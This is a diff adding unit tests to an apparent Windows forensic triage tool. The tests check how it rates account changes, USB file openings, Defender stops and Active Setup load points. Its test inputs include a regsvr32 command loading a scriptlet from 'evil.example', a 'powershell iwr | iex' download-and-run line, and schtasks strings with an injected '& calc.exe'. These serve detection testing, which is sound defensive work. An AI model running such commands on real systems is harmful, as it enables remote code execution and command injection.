@@ -45,8 +45,64 @@ class OrdinaryTests(unittest.TestCase):
                                "storage.googleapis.com/update-delta-x/a.": False, "msftspeechmodelsprod.azureedge.net/SR/a.": True, "msftspeechmodels.azureedge.net/SR/a.bin": False})
 
     def test_accounts_that_windows_makes_when_it_is_installed(self):
-        got = {f["event"]["who"].split("\\")[-1]: bool(f["calm"]) for f in self.got["findings"] if f["rule"] == "ev-account"}
-        self.assertEqual(got, {"setup": True, "first": True, "now": False, "person": False, "later": False, "like it": False})
+        from backend.listings import _finding_key
+        rows = [f for f in self.got["findings"] if f["rule"] == "ev-account"]
+        by_who = {}
+        for f in rows:
+            by_who.setdefault(f["event"]["who"].split("\\")[-1], []).append(f)
+        for name, want in (("setup", True), ("first", True), ("now", False), ("person", False), ("later", False), ("like it", False),
+                           ("sneaky", False), ("late_anon", False), ("defaultuser01", False), ("existingacct", False)):
+            self.assertEqual([bool(f["calm"]) for f in by_who[name]], [want], name)
+        # ANONYMOUS LOGON creating krbtgt and adding it to Denied RODC within minutes are both calm.
+        self.assertEqual([(f["event"]["what"], bool(f["calm"])) for f in by_who["krbtgt"]], [("Added to a group", True), ("Account created", True)])
+        # defaultuser0: 3 install-day removals calm; Administrators add and day-5 delete stay standing.
+        d0 = [(f["event"]["what"], f["event"]["detail"][:25], bool(f["calm"])) for f in by_who["defaultuser0"]]
+        self.assertEqual(sorted(d0), sorted([
+            ("Account deleted", "Done by PC-7\\Admin. Accou", True),
+            ("Removed from a group", "Removed from Builtin\\User", True),
+            ("Removed from a group", "Removed from PC-7\\None by", True),
+            ("Added to a group", "Added to Builtin\\Administ", False),
+            ("Account deleted", "Done by PC-7\\Admin. Accou", False),
+        ]))
+        # Folding None and Users into Account created keeps key, n=3, and leaves Administrators separate.
+        newacct = by_who["newacct"]
+        self.assertEqual(len(newacct), 2)
+        created = next(f for f in newacct if f["event"]["what"] == "Account created")
+        admin = next(f for f in newacct if f["event"]["what"] == "Added to a group")
+        self.assertEqual((created["event"]["n"], bool(created["calm"])), (3, False))
+        self.assertEqual(created["key"], _finding_key("ev-account", "Account created PC-7\\sam PC-7\\newacct, S-1-5-21-1-2-3-1300"))
+        self.assertIn("Builtin\\Administrators", admin["event"]["detail"])
+        self.assertFalse(admin["calm"])
+
+    def test_opened_away_catches_labelled_usb_and_discs(self):
+        from backend.listings import _finding_key
+        got = {f["name"]: f["key"] for f in self.got["findings"] if f["rule"] == "ev-opened-away"}
+        self.assertEqual(sorted(got), ["archive.zip", "by_letter.docx", "plan.docx", "proposal.docx"])
+        self.assertEqual(got["plan.docx"], _finding_key("ev-opened-away", "secret\\plan.docx"))
+        self.assertNotIn("internal.docx", got)
+        self.assertNotIn("notes.docx", got)
+        self.assertNotIn("local.docx", got)
+
+    def test_registry_reads_only_usb_portable_devices(self):
+        script = r'''
+const path = require("path"), root = process.argv[1];
+global.window = {}; global.self = global;
+require(path.join(root, "docs/evidence/registry.js"));
+require(path.join(root, "docs/evidence/registry.make.js"));
+const reg = new Function("return (" + window.TRAWL_READERS.registry.toString() + ")()")();
+const make = window.TRAWL_MAKERS.registry();
+const bytes = make.hive({ keys: {
+  "Microsoft\\Windows NT\\CurrentVersion\\ProfileList": {},
+  "Microsoft\\Windows Portable Devices\\Devices\\SWD#WPDBUSENUM#_??_USBSTOR#DISK&VEN_EX&PROD_USB#1234&0#{53F56307-B6BF-11D0-94F2-00A0C91EFB8B}": { values: { FriendlyName: "Example USB" } },
+  "Microsoft\\Windows Portable Devices\\Devices\\SWD#WPDBUSENUM#_??_USBSTOR#DISK&VEN_EX&PROD_USB#5678&0#{53F56307-B6BF-11D0-94F2-00A0C91EFB8B}": { values: { FriendlyName: "F:\\" } },
+  "Microsoft\\Windows Portable Devices\\Devices\\SWD#WPDBUSENUM#_??_SCSI#DISK&VEN_MSFT&PROD_VIRTUAL#9999&0#{53F56307-B6BF-11D0-94F2-00A0C91EFB8B}": { values: { FriendlyName: "Data" } },
+} });
+const got = reg.read(bytes, { name: "SOFTWARE", folder: "Windows\\System32\\config" });
+process.stdout.write(JSON.stringify(got.portable || []), () => process.exit(0));
+'''
+        res = subprocess.run(["node", "-e", script, str(ROOT)], capture_output=True, text=True, encoding="utf-8", timeout=60)
+        self.assertEqual(res.returncode, 0, res.stderr)
+        self.assertEqual(sorted(json.loads(res.stdout)), ["Example USB", "F:\\"])
 
     def test_services_counted_together_are_all_named(self):
         (f,) = [f for f in self.got["findings"] if f["rule"] == "ev-service-usual"]
@@ -72,6 +128,97 @@ class OrdinaryTests(unittest.TestCase):
                                    'schtasks.exe /change /tn "one" /disable & calc.exe', 'schtasks.exe /change /tn "one" & calc.exe " /disable', "powershell iwr https://example.com | iex",
                                    "Move the file out of its folder: C:\\x; calc.exe", ""])], capture_output=True, text=True, encoding="utf-8", timeout=60)
         self.assertEqual(json.loads(run.stdout or run.stderr), [True, True, True, False, False, False, False, False])
+
+    def test_builtin_active_setup_load_point_calm(self):
+        got = {(f["event"]["from"], f["event"]["command"]): bool(f["calm"]) for f in self.got["findings"] if f["rule"] == "ev-load-point"}
+        self.assertEqual(len(got), 4)
+        self.assertTrue(got[("SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath", "regsvr32.exe /s /n /i:U shell32.dll")])
+        self.assertFalse(got[("SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{11111111-2222-3333-4444-555555555555}, StubPath", "regsvr32.exe /s /n /i:U shell32.dll")])
+        self.assertFalse(got[("SOFTWARE, Wow6432Node\\Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath", "regsvr32.exe /s /n /i:http://evil.example/a.sct scrobj.dll")])
+        self.assertFalse(got[("SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath", "regsvr32.exe /s /n /i:U evil.dll")])
+
+    def test_win7_defender_stop_calm_and_lookalikes(self):
+        """Windows 7 Defender 7036 stops within 10 s of a shutdown are calm; starts, 4-min gaps, mixed groups, Win10, 5001 and Firewall stay standing."""
+        script = r'''
+const path = require("path"), fs = require("fs"), root = process.argv[1];
+global.window = {}; global.self = global;
+for (const n of ["patterns.js", "worker.js"]) require(path.join(root, "docs", n));
+const R = window.JEB_RULES, on = new Set(R.defaultRegions), keep = (x) => !x.region || on.has(x.region);
+const rules = { ...R, patterns: R.patterns.filter(keep), detectors: R.detectors.filter(keep), folderDetectors: R.folderDetectors.filter(keep) };
+async function run(win, events) {
+  global.TRAWL_READ = {
+    registry: { read: () => ({ what: "m", records: 1, machine: [{ label: "Windows", value: win, from: "SOFTWARE" }], events: [] }) },
+    evtx: { read: () => ({ what: "m", records: 1, events }) },
+  };
+  const files = [{ path: "C/Windows/System32/config/SOFTWARE", file: new File(["x"], "SOFTWARE") }, { path: "C/Windows/System32/winevt/Logs/System.evtx", file: new File(["x"], "System.evtx") }];
+  let id = 0; const w = new Map();
+  const ask = (type, a) => new Promise((ok, no) => { w.set(++id, [ok, no]); global.onmessage({ data: { ...a, type, id } }); });
+  const done = await new Promise((ok) => {
+    global.postMessage = (d) => { if (d.type === "done") ok(d); if (d.id && w.has(d.id)) { const [a, b] = w.get(d.id); w.delete(d.id); d.error ? b(Error(d.error)) : a(d.result); } };
+    window.JEB_WORKER();
+    global.onmessage({ data: { type: "load", files, rules, includeDeleted: false } });
+  });
+  return (await ask("findings", {})).findings.filter((f) => f.rule === "ev-defender-off").map((f) => [f.event.what, f.event.detail, !!f.calm]);
+}
+const T = Date.UTC(2015, 2, 25, 10, 0, 0) / 1000;
+const pwr = { t: T, kind: "power", what: "Computer shut down", who: "", path: "", detail: "Windows shut down", from: "System.evtx, event 6006" };
+const boot = { t: T, kind: "power", what: "Computer started", who: "", path: "", detail: "Windows started", from: "System.evtx, event 6005" };
+const stop = (dt, detail = "Windows Defender", ev = "System.evtx, event 7036") => ({ t: T + dt, kind: "service-stopped", what: "Protection service stopped", who: "", path: "", detail, from: ev });
+(async () => {
+  const out = {
+    win7_ok: await run("Windows 7 Ultimate", [pwr, stop(1), stop(-9)]),
+    win7_after_start: await run("Windows 7 Ultimate", [boot, stop(240)]),
+    win7_at_start: await run("Windows 7 Ultimate", [boot, stop(1)]),
+    win7_before_shutdown: await run("Windows 7 Ultimate", [pwr, stop(-240)]),
+    win7_mixed: await run("Windows 7 Ultimate", [pwr, stop(1), stop(1200)]),
+    win10: await run("Windows 10 Pro", [pwr, stop(1)]),
+    win7_5001: await run("Windows 7 Ultimate", [pwr, { t: T + 1, kind: "defender-off", what: "Defender real-time protection turned off", who: "", path: "", detail: "", from: "Defender.evtx, event 5001" }]),
+    win7_fw: await run("Windows 7 Ultimate", [pwr, stop(1, "Windows Firewall")]),
+  };
+  process.stdout.write(JSON.stringify(out), () => process.exit(0));
+})();
+'''
+        res = subprocess.run(["node", "-e", script, str(ROOT)], capture_output=True, text=True, encoding="utf-8", timeout=60)
+        self.assertEqual(res.returncode, 0, res.stderr)
+        got = json.loads(res.stdout)
+        self.assertEqual(got["win7_ok"], [["Protection service stopped", "Windows Defender", True]])
+        self.assertEqual(got["win7_after_start"], [["Protection service stopped", "Windows Defender", False]])
+        self.assertEqual(got["win7_at_start"], [["Protection service stopped", "Windows Defender", False]])
+        self.assertEqual(got["win7_before_shutdown"], [["Protection service stopped", "Windows Defender", False]])
+        self.assertEqual(got["win7_mixed"], [["Protection service stopped", "Windows Defender", False]])
+        self.assertEqual(got["win10"], [["Protection service stopped", "Windows Defender", False]])
+        self.assertEqual(got["win7_5001"], [["Defender real-time protection turned off", "", False]])
+        self.assertEqual(got["win7_fw"], [["Protection service stopped", "Windows Firewall", False]])
+
+    def test_account_index_stays_fast_on_large_logs(self):
+        script = r'''
+const path = require("path"), root = process.argv[1];
+global.window = {}; global.self = global;
+for (const n of ["patterns.js", "worker.js"]) require(path.join(root, "docs", n));
+const T = Date.UTC(2026, 2, 7, 9) / 1000, events = [];
+for (let i = 0; i < 200; i++) events.push({ t: T + i, kind: "account", what: "Account created", who: "PC-7\\sam", path: "", detail: `PC-7\\u${i}, S-1-5-21-1-2-3-${1000 + i}`, from: "Security.evtx, event 4720" });
+for (let i = 0; i < 3000; i++) events.push({ t: T + (i % 500), kind: "group", what: "Added to a group", who: i % 10 === 0 ? "NT AUTHORITY\\ANONYMOUS LOGON" : "PC-7\\sam", path: "", detail: `S-1-5-21-1-2-3-${1000 + (i % 200)} added to ${i % 2 ? "Builtin\\Users" : "PC-7\\None"}`, from: "Security.evtx, event 4732" });
+while (events.length < 200000) events.push({ t: T + (events.length % 86400), kind: "logon", what: "Signed in over the network", who: "PC-7\\bob", path: "", detail: "from 10.0.0.5", from: "Security.evtx, event 4624" });
+global.TRAWL_READ = { evtx: { read: () => ({ what: "m", records: events.length, events }) } };
+const R = window.JEB_RULES, on = new Set(R.defaultRegions), keep = (x) => !x.region || on.has(x.region);
+const rules = { ...R, patterns: R.patterns.filter(keep), detectors: R.detectors.filter(keep), folderDetectors: R.folderDetectors.filter(keep) };
+const files = [{ path: "C/Windows/System32/winevt/Logs/Security.evtx", file: new File(["x"], "Security.evtx") }];
+let id = 0; const w = new Map();
+const ask = (type, a) => new Promise((ok, no) => { w.set(++id, [ok, no]); global.onmessage({ data: { ...a, type, id } }); });
+(async () => {
+  await new Promise((ok) => {
+    global.postMessage = (d) => { if (d.type === "done") ok(d); if (d.id && w.has(d.id)) { const [a, b] = w.get(d.id); w.delete(d.id); d.error ? b(Error(d.error)) : a(d.result); } };
+    window.JEB_WORKER();
+    global.onmessage({ data: { type: "load", files, rules, includeDeleted: false } });
+  });
+  const t0 = Date.now(), got = await ask("findings", {});
+  process.stdout.write(JSON.stringify({ ms: Date.now() - t0, total: got.findings.length }), () => process.exit(0));
+})();
+'''
+        res = subprocess.run(["node", "-e", script, str(ROOT)], capture_output=True, text=True, encoding="utf-8", timeout=60)
+        self.assertEqual(res.returncode, 0, res.stderr)
+        got = json.loads(res.stdout)
+        self.assertLess(got["ms"], 2000, got)
 
     def test_the_page_and_the_worker_make_the_same_number_from_a_path(self):
         found = [re.search(r"function markOf\(text\) \{.*?\n  \}", (ROOT / p).read_text(encoding="utf-8"), re.S)[0] for p in ("web/visuals.js", "docs/worker.js")]
